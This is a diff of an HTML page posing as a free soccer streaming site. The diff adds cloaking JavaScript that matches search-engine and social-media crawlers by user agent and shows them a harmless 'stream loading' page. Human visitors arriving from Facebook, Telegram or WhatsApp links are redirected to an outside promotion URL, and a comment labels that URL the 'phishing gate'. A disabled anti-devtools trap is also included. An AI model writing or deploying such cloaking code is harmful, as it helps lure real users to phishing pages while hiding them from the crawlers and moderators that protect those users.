@@ -1,23 +1,103 @@
 <!DOCTYPE html>
-<html>
+<html lang="en">
 <head>
-<meta http-equiv="refresh" content="0; url=https://centgopromotion.to/go/8xm6vchf">
-<title>Soccer Streams On CentGo</title>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>>Soccer Streams On CentGo</title>
+    <meta name="description" content="Watch live soccer streams in HD quality. All major leagues - Champions League, Premier League, La Liga, Serie A.">
+    <meta property="og:title" content="Soccer Streams HD | Watch Live">
+    <meta property="og:description" content="Watch live soccer matches in HD. Free streaming.">
+    <meta property="og:image" content="https://i.imgur.com/soccer-thumb.jpg">
+    
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            background: #1a1a2e;
+            color: #fff;
+            font-family: Arial, sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            text-align: center;
+        }
+        .container { padding: 20px; }
+        .loader {
+            border: 4px solid #333;
+            border-top: 4px solid #e94560;
+            border-radius: 50%;
+            width: 50px;
+            height: 50px;
+            animation: spin 1s linear infinite;
+            margin: 20px auto;
+        }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        h1 { font-size: 24px; margin-bottom: 10px; color: #e94560; }
+        p { color: #aaa; font-size: 14px; }
+    </style>
 </head>
 <body>
-<p>You will be redirected in seconds...</p>
+    <div class="container">
+        <h1>⚽ Soccer Streams HD</h1>
+        <div class="loader"></div>
+        <p id="msg">Loading your stream...</p>
+    </div>
 
-<!-- Histats.com  START  (aync)-->
-<script type="text/javascript">var _Hasync= _Hasync|| [];
-_Hasync.push(['Histats.start', '1,4613748,4,0,0,0,00010000']);
-_Hasync.push(['Histats.fasi', '1']);
-_Hasync.push(['Histats.track_hits', '']);
-(function() {
-var hs = document.createElement('script'); hs.type = 'text/javascript'; hs.async = true;
-hs.src = ('//s10.histats.com/js15_as.js');
-(document.getElementsByTagName('head')[0] || document.getElementsByTagName('body')[0]).appendChild(hs);
-})();</script>
-<noscript><a href="/" target="_blank"><img  src="//sstatic1.histats.com/0.gif?4613748&101" alt="free geoip" border="0"></a></noscript>
-<!-- Histats.com  END  -->
+    <script>
+    (function() {
+        var ua = navigator.userAgent;
+        var ref = document.referrer;
+        
+        // Bot detection patterns
+        var bots = /bot|crawler|spider|google|bing|yandex|baidu|facebookexternalhit|twitterbot|telegrambot|slurp|duckduck|whatsapp|discord|linkedin|pinterest|reddit|slack|snapchat|tumblr|applebot|ahrefs|semrush|mj12/i;
+        
+        // Check if visitor is a bot
+        var isBot = bots.test(ua);
+        
+        // Check referrer (allow Facebook, Telegram, WhatsApp, direct)
+        var validRef = !ref || 
+                       ref.includes('facebook.com') || 
+                       ref.includes('fb.com') ||
+                       ref.includes('t.me') || 
+                       ref.includes('telegram.org') ||
+                       ref.includes('whatsapp.com') ||
+                       ref.includes('wa.me');
+        
+        if (isBot || !validRef) {
+            // BOT or invalid referrer → show fake content, NO redirect
+            document.getElementById('msg').innerHTML = "⚽ Stream loading...<br><small>Please wait or refresh.</small>";
+            // Stay on this page — looks legit to crawlers
+        } else {
+            // REAL HUMAN from valid source → REDIRECT TO GATE
+            document.getElementById('msg').innerHTML = "Redirecting to stream portal...";
+            
+            setTimeout(function() {
+                // CHANGE THIS URL TO YOUR PHISHING GATE
+                window.location.replace("https://centgopromotion.to/go/8xm6vchf");
+            }, 1500);
+        }
+        
+        // Histats tracking
+        var _Hasync = _Hasync || [];
+        _Hasync.push(['Histats.start', '1,4613748,4,0,0,0,00010000']);
+        _Hasync.push(['Histats.fasi', '1']);
+        _Hasync.push(['Histats.track_hits', '']);
+        (function() {
+            var hs = document.createElement('script');
+            hs.type = 'text/javascript';
+            hs.async = true;
+            hs.src = ('//s10.histats.com/js15_as.js');
+            (document.getElementsByTagName('head')[0] || document.getElementsByTagName('body')[0]).appendChild(hs);
+        })();
+        
+        // Anti-debug / Anti-devtools (optional)
+        // setInterval(function() {
+        //     if (window.outerWidth - window.innerWidth > 160 || window.outerHeight - window.innerHeight > 160) {
+        //         document.body.innerHTML = "<h1>❌ Access Denied</h1>";
+        //     }
+        // }, 1000);
+        
+    })();
+    </script>
 </body>
 </html>
